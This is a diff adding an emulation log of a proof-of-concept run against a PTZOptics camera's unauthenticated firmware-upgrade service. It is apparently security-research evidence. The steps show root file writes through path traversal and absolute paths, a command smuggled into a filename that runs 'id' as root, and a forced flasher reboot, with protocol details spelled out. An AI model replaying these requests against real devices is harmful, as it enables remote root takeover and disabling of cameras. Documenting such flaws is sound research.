@@ -1,0 +1,89 @@
+Full-system emulation, run started 2026-12-29T05:06:20 (qemu-system-arm -M virt, TCG, Debian vmlinuz-6.1.0-50-armmp,
+unmodified vendor rootfs as initramfs; only an empty /home/arm_version_file was added). The PoC client on the host
+talks to 127.0.0.1:43237 -> guest 192.168.100.88:5555. Raw logs: poc/emu/evidence_final/.
+guest console  $ netstat -lntp; ps | grep -E 'upgrade|lighttpd|nvt'; id
+  tcp 0 0 0.0.0.0:80 0.0.0.0:* LISTEN 339/lighttpd
+  tcp 0 0 0.0.0.0:5555 0.0.0.0:* LISTEN 357/upgrade
+  tcp 0 0 0.0.0.0:443 0.0.0.0:* LISTEN 339/lighttpd
+  339 root 0:00 ./lighttpd -f ../config/lighttpd.conf
+  357 root 0:00 ./upgrade
+  390 root 0:00 ./nvt
+  uid=0(root) gid=0(root) groups=0(root)
+
+[  27.8s] guest netstat: tcp 0 0 0.0.0.0:5555 0.0.0.0:* LISTEN 357/upgrade
+
+[  28.1s] step1 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  28.1s] step1 [>] 'D' request block (2320 bytes): size=232 flag=1
+                 srcfilename = 'poc_cwd.txt'
+                 srcmd5 (supplied by the client) = 17a75d1bbef333a8090659e6a7491bd7
+[  28.1s] step1 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  28.1s] step1 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 4, 'magic': 'coco'}
+[  28.9s] step1 guest console (rc=0):
+             $ readlink /proc/$(pidof upgrade)/cwd; ls -l /home/poc_cwd.txt; md5sum /home/poc_cwd.txt;
+               head -c 53 /home/poc_cwd.txt; echo
+               /home
+               -rw-r--r-- 1 root root 232 Dec 28 21:06 /home/poc_cwd.txt
+               17a75d1bbef333a8090659e6a7491bd7 /home/poc_cwd.txt
+               PTZOPTICS-B05-07 UNAUTHENTICATED WRITE PROOF via TCP
+[  30.9s] step2 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  30.9s] step2 [>] 'D' request block (2320 bytes): size=232 flag=1
+                 srcfilename = '../home/poc_b05_07_traversal'
+                 srcmd5 (supplied by the client) = 17a75d1bbef333a8090659e6a7491bd7
+[  30.9s] step2 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  30.9s] step2 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 4, 'magic': 'coco'}
+[  31.7s] step2 guest console (rc=0):
+             $ ls -l /home/poc_b05_07_traversal; md5sum /home/poc_b05_07_traversal
+               -rw-r--r-- 1 root root 232 Dec 28 21:06 /home/poc_b05_07_traversal
+               17a75d1bbef333a8090659e6a7491bd7 /home/poc_b05_07_traversal
+[  33.7s] step3 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  33.7s] step3 [>] 'D' request block (2320 bytes): size=232 flag=1
+                 srcfilename = '/etc/poc_b05_07_absolute'
+                 srcmd5 (supplied by the client) = 17a75d1bbef333a8090659e6a7491bd7
+[  33.7s] step3 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  33.7s] step3 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 4, 'magic': 'coco'}
+[  34.5s] step3 guest console (rc=0):
+             $ ls -l /etc/poc_b05_07_absolute; md5sum /etc/poc_b05_07_absolute
+               -rw-r--r-- 1 root root 232 Dec 28 21:06 /etc/poc_b05_07_absolute
+               17a75d1bbef333a8090659e6a7491bd7 /etc/poc_b05_07_absolute
+[  36.6s] step4 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  36.6s] step4 [>] 'D' request block (2320 bytes): size=232 flag=1
+                 srcfilename = 'poc_wrongmd5.txt'
+                 srcmd5 (supplied by the client) = 00000000000000000000000000000000
+[  36.6s] step4 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  36.6s] step4 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 5, 'magic': 'coco'}
+[  37.3s] step4 guest console (rc=1):
+             $ ls -l /home/poc_wrongmd5.txt
+               ls: /home/poc_wrongmd5.txt: No such file or directory
+[  39.4s] step5 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  39.4s] step5 [>] 'D' request block (2320 bytes): size=1 flag=1
+                 srcfilename = 'x; id > poc_b05_07_cmdin;'
+                 srcmd5 (supplied by the client) = 7fc56270e7a70fa81a5935b72eacbe29
+[  39.4s] step5 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  39.4s] step5 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 5, 'magic': 'coco'}
+[  40.1s] step5 guest console (rc=0):
+             $ cat /home/poc_b05_07_cmdin; ls -l /home/poc_b05_07_cmdin
+               uid=0(root) gid=0(root)
+               -rw-r--r-- 1 root root 24 Dec 28 21:06 /home/poc_b05_07_cmdin
+[  42.2s] step6 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  42.2s] step6 [>] 'D' request block (2320 bytes): size=232 flag=1
+                 srcfilename = '../dev/poc_plain.img'
+                 srcmd5 (supplied by the client) = 17a75d1bbef333a8090659e6a7491bd7
+[  42.2s] step6 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  42.2s] step6 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 4, 'magic': 'coco'}
+[  42.9s] step6 guest console (rc=0):
+             $ ls -l /dev/poc_plain.img; md5sum /dev/poc_plain.img
+               -rw-r--r-- 1 root root 232 Dec 28 21:07 /dev/poc_plain.img
+               17a75d1bbef333a8090659e6a7491bd7 /dev/poc_plain.img
+[  45.0s] step7 [*] TCP connect 127.0.0.1:43237 - OK (no banner, no auth prompt)
+[  45.0s] step7 [>] 'D' request block (2320 bytes): size=0 flag=1
+                 srcfilename = '../dev/onvif_upgrade_flag'
+                 srcmd5 (supplied by the client) = d41d8cd98f00b204e9800998ecf8427e
+[  45.0s] step7 [<] reply #1: {'len': 2320, 'cmd': 'D', 'status': 3, 'magic': 'coco'}
+[  45.0s] step7 [<] reply #2: {'len': 2320, 'cmd': 'D', 'status': 4, 'magic': 'coco'}
+[  51.2s] step7 guest console (rc=0):
+             $ ls -l /dev/onvif_upgrade_flag /dev/poc_plain.img; netstat -lntp | grep ':5555 '
+               -rw-r--r-- 1 root root 0 Dec 28 21:07 /dev/onvif_upgrade_flag
+               -rw-r--r-- 1 root root 232 Dec 28 21:07 /dev/poc_plain.img
+               tcp 0 0 0.0.0.0:5555 0.0.0.0:* LISTEN 357/upgrade
+[  53.2s] waiting up to 60 s for the vendor flasher thread to finish (it reboots the guest)
+[  70.2s] guest rebooted after arming: True
